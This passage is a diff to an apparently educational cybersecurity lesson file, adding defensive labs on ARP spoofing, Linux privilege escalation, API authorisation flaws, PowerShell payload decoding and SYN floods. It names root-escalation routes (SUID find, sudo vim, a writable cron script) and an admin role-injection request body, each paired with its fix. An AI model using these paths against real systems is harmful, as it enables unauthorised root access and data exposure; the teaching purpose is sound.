@@ -1554,6 +1554,46 @@
   "card": "Flip cards, then a quick-fire drill"
  },
  {
+  "id": "bits-on-the-wire",
+  "kind": "bits",
+  "lesson": "networking",
+  "category": "Networking",
+  "track": "Networking",
+  "minutes": 8,
+  "title": "Bits on the wire: binary, hex and text",
+  "card": "Watch a word cross a cable as ones and zeros",
+  "skill": "Convert between characters, numbers, binary and hex",
+  "intro": "Computers only send ones and zeros. Send a word and watch each letter become a number, then eight bits, then a signal on the cable. Then build bytes yourself.",
+  "simplification": "Simplified: each character is one ASCII byte, sent one bit at a time as a high or low level. Real Ethernet wraps bytes in frames with addresses and checks, and encodes the bits onto the cable in cleverer ways (gigabit Ethernet sends five signal levels on four pairs at once). Characters outside ASCII, like é or an emoji, use UTF-8 and take two to four bytes.",
+  "tasks": [
+   {
+    "id": "send",
+    "text": "Send a word down the wire and watch it arrive.",
+    "why": "Each character became a number, the number became eight bits, and the bits crossed the cable as high and low signals. The receiver rebuilt the word from them."
+   },
+   {
+    "id": "upper",
+    "text": "Use the switches to make capital A, which is 65.",
+    "why": "65 is 64 + 1, so only the bits worth 64 and 1 are on: 0100 0001. In hex that's 0x41: 0100 is 4 and 0001 is 1."
+   },
+   {
+    "id": "lower",
+    "text": "Now make lower-case a. Only one switch needs to change.",
+    "why": "a is 97, which is A plus 32. Capital and lower-case letters differ by one bit, the one worth 32."
+   },
+   {
+    "id": "digit",
+    "text": "Make the character 7: the key you type, not the number seven.",
+    "why": "The digit 7 is stored as 55 (0x37). Digits 0 to 9 are 48 to 57, so \"7\" typed into a form is text until a program converts it."
+   },
+   {
+    "id": "full",
+    "text": "Turn every switch on. What's the biggest number one byte can hold?",
+    "why": "1111 1111 is 255, or 0xFF. A byte holds 256 values, 0 to 255, which is why each part of an IPv4 address stops at 255."
+   }
+  ]
+ },
+ {
   "id": "subnetting",
   "title": "Subnetting trainer",
   "kind": "subnet",
@@ -3019,6 +3059,46 @@
   "title": "Telnet vs SSH: what a sniffer sees",
   "intro": "Old protocols like Telnet send your password across the network in plain text. Send a login over Telnet and then SSH, and watch exactly what someone listening on the wire captures.",
   "card": "Sniff a login and see what encryption hides"
+ },
+ {
+  "id": "man-in-the-middle",
+  "kind": "mitm",
+  "lesson": "networking",
+  "category": "Network security",
+  "track": "Networking",
+  "minutes": 10,
+  "title": "Man in the middle: ARP spoofing, watched",
+  "card": "Watch forged ARP replies bend traffic through a laptop",
+  "skill": "Spot ARP spoofing in arp -a and stop it with Dynamic ARP Inspection",
+  "intro": "Devices on a network find each other with ARP, and they believe any answer. Watch a laptop on the same network lie about who it is, see the traffic bend through it, then catch it and stop it.",
+  "simplification": "Simplified: one PC, one gateway and one switch, and the laptop sends its forged replies once (real tools such as Ettercap or Bettercap repeat them every few seconds so the caches never recover). Dynamic ARP Inspection checks replies against the switch's DHCP snooping table (or ARP access lists for fixed addresses) and is turned on per VLAN, for example ip arp inspection vlan 10 on a Cisco switch. Real ARP entries also age out on their own after a few minutes. Defender's view: only test networks you are authorised to.",
+  "tasks": [
+   {
+    "id": "normal",
+    "text": "Visit a website on the clean network and watch where the frames go.",
+    "why": "The PC looked up the gateway's IP in its ARP cache, got the gateway's real MAC, and sent the frames straight there. The switch delivers by MAC address, so the cache decides the route."
+   },
+   {
+    "id": "poison",
+    "text": "Send the forged ARP replies, then visit the website again.",
+    "why": "ARP has no checks: a device updates its cache from any reply, even one it never asked for. Now both the PC and the gateway send each other's traffic to the laptop, which passes it on. The page still loads, so nobody notices."
+   },
+   {
+    "id": "spot",
+    "text": "Run arp -a on the PC and find the line that gives the attack away.",
+    "why": "Two IP addresses sharing one physical address is the classic sign of ARP spoofing, especially when one of them is the gateway. Monitoring tools such as arpwatch alert on exactly this change."
+   },
+   {
+    "id": "outage",
+    "text": "Turn the laptop's forwarding off and visit the website.",
+    "why": "Without forwarding, the frames stop at the laptop and the PC loses the internet. A careless attacker causes an outage, and the outage is often how it gets found."
+   },
+   {
+    "id": "defend",
+    "text": "Turn on Dynamic ARP Inspection, clear the caches, and show the forged replies failing.",
+    "why": "DAI stops new forged replies at the switch, but it can't fix entries that were already poisoned: those need clearing or ageing out. With both done, the traffic goes straight to the gateway again."
+   }
+  ]
  },
  {
   "id": "cable-wiring",
@@ -5872,6 +5952,113 @@
   "card": "Read rwx, then fix a file anyone can open"
  },
  {
+  "id": "three-ways-to-root",
+  "kind": "privesc",
+  "lesson": "linux",
+  "stage": "diagnose",
+  "safety": "sim",
+  "category": "Linux",
+  "track": "Linux",
+  "minutes": 12,
+  "title": "Three ways to root: a privilege escalation audit",
+  "card": "Close the three ways a user could become root",
+  "skill": "Find and fix SUID, cron and sudo misconfigurations on Linux",
+  "intro": "A pen test found that any user on web-01 could become root in three ways. You're the admin. Find each one, close it, and watch the paths to root shut.",
+  "simplification": "Simplified: a small shell with only the commands this lab needs, one admin and one developer account, no password prompts, and illustrative file sizes and dates. The SUID programs are the ones a fresh Ubuntu 22.04 server has, plus the one that shouldn't be there. On a real server, edit sudoers with visudo, check /etc/cron.d and each user's crontab too, and confirm with an audit tool such as Lynis. Defender's view: only audit machines you're responsible for.",
+  "tasks": [
+   {
+    "id": "hunt",
+    "text": "Search the whole server for programs with the SUID bit.",
+    "nudge": "A SUID program runs as its owner (here root), whoever starts it. find can search by permission: -perm -4000 means the SUID bit is set.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "find / -perm -4000 -type f 2>/dev/null",
+      "Searches from / for files with the SUID bit; 2>/dev/null hides the folders you can't read."
+     ]
+    ],
+    "why": "Most of these are meant to be SUID: passwd lets you change your own password, sudo and su switch user. /usr/bin/find isn't one of them. Comparing against a fresh install's list is how the odd one out shows up."
+   },
+   {
+    "id": "suid",
+    "text": "Take the SUID bit off the program that shouldn't have it.",
+    "nudge": "chmod can remove one bit: u-s takes setuid away. The file belongs to root, so the command needs sudo.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "sudo chmod u-s /usr/bin/find",
+      "Removes the SUID bit; find keeps working, as you."
+     ]
+    ],
+    "why": "find can run other programs (its -exec option). With SUID it ran them as root for anyone, one step from a root shell. GTFOBins lists the common programs that can be abused like this."
+   },
+   {
+    "id": "look",
+    "text": "Find what root runs on a schedule, and check who can change it.",
+    "nudge": "System-wide scheduled jobs are listed in /etc/crontab. Read it, then look at the permissions of the script on its last line.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "cat /etc/crontab",
+      "Shows the system's scheduled jobs and which user each runs as."
+     ],
+     [
+      "web-01",
+      "pc",
+      "ls -l /opt/scripts/cleanup.sh",
+      "Shows who owns the script and who may change it."
+     ]
+    ],
+    "why": "The last line runs /opt/scripts/cleanup.sh as root every five minutes, and rwxrwxrwx means anyone can edit it. Whatever someone adds to that script, root runs within five minutes."
+   },
+   {
+    "id": "cron",
+    "text": "Stop everyone but root changing that script, and keep it runnable.",
+    "nudge": "Take write away from the group and everyone else, and leave execute on. A three-digit mode does it in one go.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "sudo chmod 755 /opt/scripts/cleanup.sh",
+      "755 is rwxr-xr-x: root edits and runs it, others can only read and run."
+     ]
+    ],
+    "why": "Now only root can change what root runs. Check the folders above it as well: if anyone could write to /opt/scripts, they could swap the file for their own."
+   },
+   {
+    "id": "rule",
+    "text": "Find out what dev is allowed to run with sudo.",
+    "nudge": "sudo -l lists what a user may run. Add -U and a username to ask about someone else.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "sudo -l -U dev",
+      "Lists dev's sudo rules."
+     ]
+    ],
+    "why": "(ALL) NOPASSWD: /usr/bin/vim lets dev run vim as root with no password, and vim can start a shell, which would be a root shell. The rule meant \"edit the web config\" and gave away the whole server."
+   },
+   {
+    "id": "sudo",
+    "text": "Remove dev's vim rule.",
+    "nudge": "The rule lives in its own file in /etc/sudoers.d. Deleting that file removes the rule.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "sudo rm /etc/sudoers.d/dev",
+      "Deletes the drop-in file that holds the rule."
+     ]
+    ],
+    "why": "Ask again with sudo -l -U dev: dev isn't allowed sudo now. To let dev edit one config file safely, give them sudoedit for that file, written with visudo, which checks the syntax before saving."
+   }
+  ]
+ },
+ {
   "id": "hashing",
   "kind": "hashing",
   "category": "Cryptography",
@@ -7331,6 +7518,52 @@
   ]
  },
  {
+  "id": "write-the-finding",
+  "kind": "finding",
+  "lesson": "vuln-management",
+  "stage": "diagnose",
+  "category": "Ethical hacking",
+  "track": "Ethical hacking",
+  "minutes": 12,
+  "title": "Write the finding: from evidence to a report and debrief",
+  "card": "Turn test evidence into a finding the client acts on",
+  "skill": "Write a pen test finding (title, CVSS, impact, steps, fix) and debrief the client",
+  "intro": "A test found that Wrenfield & Co's shop API shows any customer's orders to anyone signed in. Write it up so the client understands it, trusts it and can fix it, then answer their questions.",
+  "simplification": "Simplified: one finding chosen from options rather than written from scratch, and a three-question debrief. A full report also has an executive summary, scope and methodology, every finding ranked, and an appendix of evidence; many testers also give a business risk rating alongside CVSS. The test used accounts the client supplied, so the data shown is test data. Not legal advice: breach reporting is the client's data protection lead's decision.",
+  "tasks": [
+   {
+    "id": "title",
+    "text": "Give the finding a title and say exactly what's affected.",
+    "why": "A title says what someone could do, in plain words; the affected line names the host and endpoint so the fix and re-test hit the same thing."
+   },
+   {
+    "id": "score",
+    "text": "Score it with the right CVSS 3.1 vector.",
+    "why": "Network, low complexity, needs a customer login, no user action, reads everything, changes nothing: 6.5 Medium. Each metric is a fact you can defend."
+   },
+   {
+    "id": "impact",
+    "text": "Write the impact for the people who decide on the fix.",
+    "why": "Who could do what, to how many, and why it matters, with no jargon and no exaggeration. That's what gets a fix funded today."
+   },
+   {
+    "id": "steps",
+    "text": "Put the steps to reproduce in order.",
+    "why": "Anyone following them should see the same result. Use the client's test accounts, never a real customer's."
+   },
+   {
+    "id": "fix",
+    "text": "Recommend the fix and choose how to show the evidence.",
+    "why": "Fix the cause in the code and prove it with a test. Mask tokens and personal details: reports get forwarded."
+   },
+   {
+    "id": "debrief",
+    "text": "Answer the client's three questions in the debrief.",
+    "why": "Say what you know, what you don't, and how they can find out. Urgent where it's earned, honest where it isn't, and the legal call stays with them."
+   }
+  ]
+ },
+ {
   "id": "cleanup-log",
   "kind": "doc",
   "category": "Ethical hacking",
@@ -7801,6 +8034,83 @@
   ]
  },
  {
+  "id": "talk-to-the-api",
+  "kind": "api",
+  "lesson": "web-access",
+  "category": "Web & cloud",
+  "track": "Web security",
+  "minutes": 12,
+  "title": "Talk to the API: JSON and two classic flaws",
+  "card": "Send requests, read JSON, find what the API forgot to check",
+  "skill": "Read API requests and JSON, and spot broken object and property level authorisation",
+  "intro": "Apps talk to servers through APIs: a request goes out, JSON comes back. Use Wrenfield & Co's shop API as a customer, then find two things it forgot to check, and fix them.",
+  "simplification": "Simplified: a handful of endpoints answered inside the page, with no real network. The token is a JWT with a made-up signature, and the server takes your role from its own database, not from the token. Real APIs also rate-limit, log and send more headers, and error wording varies. These two flaws are API1 and API3 in the OWASP API Security Top 10 (2023). Only test APIs you are authorised to.",
+  "tasks": [
+   {
+    "id": "me",
+    "text": "Ask the API for your own profile.",
+    "nudge": "Choose GET /api/v1/me in the list of what the API offers, and send it with your token.",
+    "fill": {
+     "method": "GET",
+     "path": "/api/v1/me"
+    },
+    "why": "GET reads without changing anything. JSON is keys in double quotes, then a colon and a value: strings in quotes, numbers without. Your id is 1042."
+   },
+   {
+    "id": "own",
+    "text": "Open one of your own orders.",
+    "nudge": "List your orders with GET /api/v1/orders, then ask for one by its ID.",
+    "fill": {
+     "method": "GET",
+     "path": "/api/v1/orders/5001"
+    },
+    "why": "An ID in the path picks one object: /orders/5001. JSON nests objects { } and lists [ ] inside each other, like the items in this order."
+   },
+   {
+    "id": "json",
+    "text": "Send a PATCH with a mistake in its JSON, and read the error.",
+    "nudge": "Change your name with PATCH /api/v1/me, but use single quotes or leave a comma at the end.",
+    "fill": {
+     "method": "PATCH",
+     "path": "/api/v1/me",
+     "body": "{'name': 'Riley'}"
+    },
+    "why": "400 Bad Request means the server couldn't read what you sent. JSON is strict: double quotes only, a comma between pairs and none after the last."
+   },
+   {
+    "id": "bola",
+    "text": "Your orders are 5001 and 5003. Try the one in between.",
+    "nudge": "Ask for /api/v1/orders/5002. It isn't yours.",
+    "fill": {
+     "method": "GET",
+     "path": "/api/v1/orders/5002"
+    },
+    "why": "The API checked that you were signed in, but not that the order was yours: broken object level authorisation (OWASP API1), often called IDOR. Another customer's address, phone and card digits, for changing one number."
+   },
+   {
+    "id": "mass",
+    "text": "Make yourself an admin, then list every user.",
+    "nudge": "PATCH /api/v1/me is meant for name and email. What if your JSON also says \"role\": \"admin\"? Then try GET /api/v1/admin/users.",
+    "fill": {
+     "method": "PATCH",
+     "path": "/api/v1/me",
+     "body": "{\"name\": \"Riley Shaw\", \"role\": \"admin\"}"
+    },
+    "why": "The server copied every field in your JSON onto your account, role included. That's mass assignment, part of OWASP API3 (broken object property level authorisation)."
+   },
+   {
+    "id": "fix",
+    "text": "Turn both fixes on, then send both attacks again and watch them fail.",
+    "nudge": "With both fixes on, ask for order 5002 and send the role PATCH again. You want a 404 and a 400.",
+    "fill": {
+     "method": "GET",
+     "path": "/api/v1/orders/5002"
+    },
+    "why": "The owner check answers 404, not 403, so it doesn't even confirm the order exists. The allow-list rejects role outright. Both checks live on the server, because anything the app sends can be changed by the person using it."
+   }
+  ]
+ },
+ {
   "id": "idor-log",
   "kind": "log",
   "category": "Web & cloud",
@@ -8059,6 +8369,41 @@
   ]
  },
  {
+  "id": "peel-the-payload",
+  "kind": "peel",
+  "lesson": "malware",
+  "category": "SOC & incident response",
+  "track": "SOC",
+  "minutes": 10,
+  "title": "Peel the payload: decode an obfuscated command",
+  "card": "Unwrap a hidden PowerShell command layer by layer",
+  "skill": "Decode Base64, UTF-16LE and reversed strings to find a payload's indicators",
+  "intro": "An alert shows PowerShell started with a long encoded command. Attackers wrap commands in layers so nothing readable shows up. Peel each layer with the right operation until you can see what it does.",
+  "simplification": "Simplified: one sample with four layers, and operations named as in CyberChef (From Base64, then decoding text as UTF-16LE or UTF-8). Real samples add compression, XOR, split strings and odd capitals. PowerShell script block logging (event ID 4104) records each layer as it runs, which often does this peeling for you. Never run a sample to see what it does: decode it as text, as here. The address is a documentation range.",
+  "tasks": [
+   {
+    "id": "first",
+    "text": "Decode the -EncodedCommand.",
+    "why": "PowerShell's -EncodedCommand is Base64 of UTF-16LE text: two bytes for every letter, which is why From Base64 alone shows a dot between the letters. The command line then has no readable words for a search to find."
+   },
+   {
+    "id": "second",
+    "text": "Peel the next layer.",
+    "why": "The script decodes Base64 again, this time as UTF-8, and runs the result with IEX (Invoke-Expression). A second wrapper beats tools that only decode one layer."
+   },
+   {
+    "id": "url",
+    "text": "Find the address it downloads from.",
+    "why": "-join $u[-1..-$u.Length] reads the string backwards, so the address never appears forwards anywhere. DownloadString with IEX runs the downloaded script from memory without saving a file, which is called fileless."
+   },
+   {
+    "id": "act",
+    "text": "Decide what to block and what to detect.",
+    "why": "Block the server, hunt for other machines that contacted it, and detect the technique itself. A Base64 string changes with every copy; the behaviour doesn't."
+   }
+  ]
+ },
+ {
   "id": "malware-tree",
   "kind": "log",
   "category": "SOC & incident response",
@@ -8204,6 +8549,51 @@
    {
     "label": "NCSC: Mitigating malware and ransomware attacks",
     "url": "https://www.ncsc.gov.uk/guidance/mitigating-malware-and-ransomware-attacks"
+   }
+  ]
+ },
+ {
+  "id": "syn-flood",
+  "kind": "synflood",
+  "lesson": "ddos",
+  "category": "Network security",
+  "track": "Networking",
+  "minutes": 8,
+  "title": "Hold the door: a SYN flood",
+  "card": "Watch spoofed SYNs fill a server's queue",
+  "skill": "Explain how a SYN flood works and what each defence buys",
+  "intro": "Every new connection starts with a three-way handshake, and the server keeps a slot for each one it has started. Fill the slots with handshakes that never finish and real visitors are turned away.",
+  "simplification": "Simplified: four real visitors a second, a fixed attack rate, and a server that gives up on a half-open connection after a set time (on Linux, tcp_synack_retries=5 means about 63 seconds). The queue size is net.ipv4.tcp_max_syn_backlog together with the listening program's own backlog. Linux has SYN cookies on by default (tcp_syncookies=1) and uses them only once the queue overflows; the log line is as Ubuntu 20.04 (Linux 5.4) prints it, and newer kernels also print the listening address. Floods big enough to fill the internet link itself need help upstream, from the provider or a scrubbing service. Defender's view: never test against systems you don't own.",
+  "tasks": [
+   {
+    "id": "normal",
+    "text": "Run with no attack and watch the queue.",
+    "why": "Each visitor's slot is used for a moment: SYN in, SYN-ACK out, ACK back, and the connection moves on. The queue stays almost empty."
+   },
+   {
+    "id": "flood",
+    "text": "Turn the attack on (40 a second) and run it with the default settings.",
+    "why": "Spoofed SYNs come from addresses that never reply, so each slot waits for an ACK that never arrives. 256 slots at 40 a second are gone in under seven seconds, and then real visitors are refused."
+   },
+   {
+    "id": "bigger",
+    "text": "Make the queue four times bigger and run the flood again.",
+    "why": "A bigger queue only delays the problem: 1,024 slots last about 25 seconds instead of 6. The attacker can always send more."
+   },
+   {
+    "id": "shorter",
+    "text": "Find a setting that keeps every visitor in at 40 SYNs a second, without SYN cookies.",
+    "why": "Giving up sooner frees slots faster. At 40 a second, each held 5 seconds, the attack can only hold 200 slots, which fits in 256."
+   },
+   {
+    "id": "louder",
+    "text": "Keep that setting and turn the attack up to 400 a second.",
+    "why": "400 a second held for 5 seconds needs 2,000 slots, more than either queue has. Tuning the queue loses as soon as the attacker turns it up."
+   },
+   {
+    "id": "cookies",
+    "text": "Turn SYN cookies on and find out whether any visitor is refused.",
+    "why": "With SYN cookies the server stops keeping a slot once the queue is full. It encodes the connection details in the SYN-ACK's sequence number and rebuilds them from the visitor's ACK, so spoofed SYNs cost it nothing."
    }
   ]
  },
@@ -10487,6 +10877,45 @@
   ]
  },
  {
+  "id": "attack-path",
+  "kind": "attackpath",
+  "lesson": "attack-models",
+  "stage": "diagnose",
+  "also": [
+   "soc"
+  ],
+  "category": "SOC & incident response",
+  "track": "SOC",
+  "minutes": 10,
+  "title": "The attack path: where would you catch it?",
+  "card": "Pick two detections and replay an intrusion",
+  "skill": "Place detections along an attack path and explain defence in depth",
+  "intro": "An intrusion crosses a law firm's network in five steps over one working day. You can afford two detections. Choose them, replay it, and see where it's caught and what was lost.",
+  "simplification": "Simplified: one intrusion in five steps, and defences that always work when they apply. Real detections miss and raise false alarms, an alert only helps if someone acts on it in time, and attackers change their next step when blocked. The steps use MITRE ATT&CK IDs: T1566.001 and T1566.002 (phishing attachment and link), T1053.005 (scheduled task), T1003.001 (LSASS memory), T1021.001 (Remote Desktop) and T1567.002 (exfiltration to cloud storage).",
+  "tasks": [
+   {
+    "id": "watch",
+    "text": "Replay it with no defences and watch the whole intrusion.",
+    "why": "Five steps across a working day, and each leaves a trace: a new scheduled task, a read of LSASS memory, Remote Desktop from a desk PC, a big upload. The question is which traces you watch."
+   },
+   {
+    "id": "late",
+    "text": "Stop it only at the last step, and see what that costs.",
+    "why": "The upload alert works, but about 600 MB had already gone. Detecting late limits the damage; it doesn't prevent it."
+   },
+   {
+    "id": "early",
+    "text": "Catch the attachment version before it can steal a password.",
+    "why": "Blocking the attachment, or alerting on the new scheduled task two minutes later, stops it before any credentials or files are touched."
+   },
+   {
+    "id": "both",
+    "text": "Now it starts with a link. Choose two defences that stop both versions before any data leaves.",
+    "why": "Sandboxing only reads attachments, so a link walks straight past it. With layers, one miss isn't the end: a later control catches what an earlier one missed. That's defence in depth."
+   }
+  ]
+ },
+ {
   "id": "which-model-fits",
   "kind": "doc",
   "category": "Governance",
@@ -12744,7 +13173,10 @@
   "track": "Governance",
   "minutes": 10,
   "lesson": "risk",
-  "matrixReveal": [0, 1],
+  "matrixReveal": [
+   0,
+   1
+  ],
   "title": "Build the risk register",
   "skill": "Score, rank and treat risks like a GRC analyst",
   "card": "Likelihood × impact, then decide",
@@ -13401,5 +13833,4620 @@
     ]
    }
   ]
+ },
+ {
+  "id": "tool-move",
+  "safety": "sim",
+  "title": "Where am I?",
+  "kind": "terminal",
+  "category": "Linux",
+  "track": "Linux",
+  "minutes": 8,
+  "skill": "Find the folder you are in and move into another",
+  "card": "Name the folder, then go into notes",
+  "intro": "You are logged in. Before you read or change anything, find out where you are.",
+  "simplification": "A simulated Ubuntu-style shell with a small file system. It is not your computer.",
+  "user": "analyst",
+  "host": "web-01",
+  "home": "/home/analyst",
+  "fs": {
+   "/": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst/notes": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst/notes/handover.txt": {
+    "type": "file",
+    "owner": "analyst",
+    "mode": "rw-r--r--",
+    "content": "Night shift: the backup did not run."
+   }
+  },
+  "tasks": [
+   {
+    "id": "where",
+    "text": "Print the folder you are in.",
+    "hint": "pwd",
+    "nudge": "One command prints the folder (print working directory).",
+    "why": "On a server, the first mistake is acting in the wrong folder.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "pwd",
+      "Prints the folder you are in. You start in your home folder."
+     ]
+    ],
+    "check": {
+     "ran": [
+      "pwd"
+     ]
+    }
+   },
+   {
+    "id": "list",
+    "text": "List what is in this folder.",
+    "hint": "ls",
+    "nudge": "The list command takes no file name when you mean 'here'.",
+    "why": "You need to see the names before you can open one.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "ls",
+      "Lists the names in the folder you are in."
+     ]
+    ],
+    "check": {
+     "ran": [
+      "ls"
+     ]
+    }
+   },
+   {
+    "id": "enter",
+    "text": "Go into the notes folder.",
+    "hint": "cd notes",
+    "nudge": "cd moves you. The folder is called notes.",
+    "why": "The note is not in your home folder. You have to move to it.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "cd notes",
+      "Moves you into notes. pwd afterwards would print the longer path."
+     ]
+    ],
+    "check": {
+     "cwd": "/home/analyst/notes"
+    }
+   }
+  ]
+ },
+ {
+  "id": "tool-make",
+  "safety": "sim",
+  "title": "Make a place for the notes",
+  "kind": "terminal",
+  "category": "Linux",
+  "track": "Linux",
+  "minutes": 6,
+  "skill": "Make a folder and an empty file",
+  "card": "A folder, then a file inside it",
+  "intro": "The night shift left nowhere to put today's notes. Make a folder, then an empty file inside it.",
+  "simplification": "A simulated Ubuntu-style shell with a small file system. It is not your computer.",
+  "user": "analyst",
+  "host": "web-01",
+  "home": "/home/analyst",
+  "fs": {
+   "/": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   }
+  },
+  "tasks": [
+   {
+    "id": "folder",
+    "text": "Make a folder called reports in this folder.",
+    "hint": "mkdir reports",
+    "nudge": "Name the new folder. You do not need to move into it yet.",
+    "why": "A folder is how you keep one job's files together.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "mkdir reports",
+      "Creates reports in the folder you are in, which is your home folder."
+     ]
+    ],
+    "check": {
+     "exists": "/home/analyst/reports"
+    }
+   },
+   {
+    "id": "file",
+    "text": "Make an empty file called today.txt inside reports.",
+    "hint": "touch reports/today.txt",
+    "nudge": "Put the folder name in the path, so the empty file is created inside it.",
+    "why": "An empty file is a place to write into later. The path says which folder it belongs to.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "touch reports/today.txt",
+      "Creates an empty file. The reports/ in front puts it in that folder."
+     ]
+    ],
+    "check": {
+     "exists": "/home/analyst/reports/today.txt"
+    }
+   }
+  ]
+ },
+ {
+  "id": "tool-read",
+  "safety": "sim",
+  "title": "Read the handover",
+  "kind": "terminal",
+  "category": "Linux",
+  "track": "Linux",
+  "minutes": 6,
+  "skill": "Print a file to the screen",
+  "card": "Open the note the night shift left",
+  "intro": "A note is sitting in your home folder. Read it before you change anything.",
+  "simplification": "A simulated Ubuntu-style shell with a small file system. It is not your computer.",
+  "user": "analyst",
+  "host": "web-01",
+  "home": "/home/analyst",
+  "fs": {
+   "/": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst/handover.txt": {
+    "type": "file",
+    "owner": "analyst",
+    "mode": "rw-r--r--",
+    "content": "The backup at /opt/backup did not run.\nFailed SSH logins are in /var/log/auth.log."
+   }
+  },
+  "tasks": [
+   {
+    "id": "read",
+    "text": "Read handover.txt.",
+    "hint": "cat handover.txt",
+    "nudge": "One command prints a whole file. It is in this folder.",
+    "why": "Read the note before you act on it. cat prints a file to the screen.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "cat handover.txt",
+      "Prints the note. It points at a backup and a log."
+     ]
+    ],
+    "check": {
+     "read": "/home/analyst/handover.txt"
+    }
+   }
+  ]
+ },
+ {
+  "id": "tool-head",
+  "safety": "sim",
+  "title": "Read the top and bottom of a log",
+  "kind": "terminal",
+  "category": "Linux",
+  "track": "Linux",
+  "minutes": 8,
+  "skill": "Read the first and last lines of a long file",
+  "card": "Compare the first five and last five lines",
+  "intro": "A long log can tell you different things at each end. Use head to read the first five lines, then tail to read the last five lines of the same file.",
+  "simplification": "A simulated Ubuntu-style shell with a small file system. It is not your computer.",
+  "user": "analyst",
+  "host": "web-01",
+  "home": "/home/analyst",
+  "fs": {
+   "/": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   },
+   "/var": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/var/log": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/var/log/syslog": {
+    "type": "file",
+    "owner": "root",
+    "mode": "rw-r--r--",
+    "content": "Nov 12 00:00:01 web-01 kernel: Linux version 6.8.0\nNov 12 00:00:02 web-01 kernel: Command line: BOOT_IMAGE=/vmlinuz\nNov 12 00:00:03 web-01 systemd: Started Journal Service\nNov 12 00:00:04 web-01 sshd: Server listening on 0.0.0.0 port 22\nNov 12 00:00:05 web-01 cron: (root) CMD (run-parts /etc/cron.hourly)\nNov 12 02:13:21 web-01 sshd: Failed password for root from 203.0.113.45\nNov 12 02:13:24 web-01 sshd: Failed password for root from 203.0.113.45\nNov 12 02:14:02 web-01 sshd: Failed password for invalid user admin from 203.0.113.45\nNov 12 02:19:47 web-01 sshd: Accepted password for backup from 203.0.113.45\nNov 12 03:00:01 web-01 cron: (root) CMD (test -x /usr/sbin/anacron)\nNov 12 04:11:08 web-01 sshd: Failed password for analyst from 198.51.100.20\nNov 12 06:40:12 web-01 systemd: Started Session 14 of user analyst"
+   }
+  },
+  "tasks": [
+   {
+    "id": "first",
+    "text": "Show the first five lines of /var/log/syslog.",
+    "hint": "head -n 5 /var/log/syslog",
+    "nudge": "Ask for the first five lines only. Printing the whole file is the long way.",
+    "why": "The start of a log is often the boot. Five lines is enough to see it, and the rest stays put.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "head -n 5 /var/log/syslog",
+      "Prints five lines from the top. The login attempts further down are not included."
+     ]
+    ],
+    "check": {
+     "head": {
+      "file": "/var/log/syslog",
+      "n": 5
+     }
+    }
+   },
+   {
+    "id": "end",
+    "text": "Now show the last five lines of /var/log/syslog.",
+    "hint": "tail -n 5 /var/log/syslog",
+    "nudge": "tail reads from the bottom. Ask for the last five lines of the same log.",
+    "why": "head reads from the start; tail reads from the end. The same log can answer different questions depending on which end you read.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "tail -n 5 /var/log/syslog",
+      "Prints the five newest lines at the bottom. The boot messages at the top are not included."
+     ]
+    ],
+    "check": {
+     "tail": {
+      "file": "/var/log/syslog",
+      "n": 5
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "tool-grep",
+  "safety": "sim",
+  "title": "Find the failed logins",
+  "kind": "terminal",
+  "category": "Linux",
+  "track": "Linux",
+  "minutes": 8,
+  "skill": "Search a log for one word",
+  "card": "Keep only the lines that say Failed",
+  "intro": "The log is long. You only want the lines that say the login failed.",
+  "simplification": "A simulated Ubuntu-style shell with a small file system. It is not your computer.",
+  "user": "analyst",
+  "host": "web-01",
+  "home": "/home/analyst",
+  "fs": {
+   "/": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   },
+   "/var": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/var/log": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/var/log/auth.log": {
+    "type": "file",
+    "owner": "root",
+    "mode": "rw-r--r--",
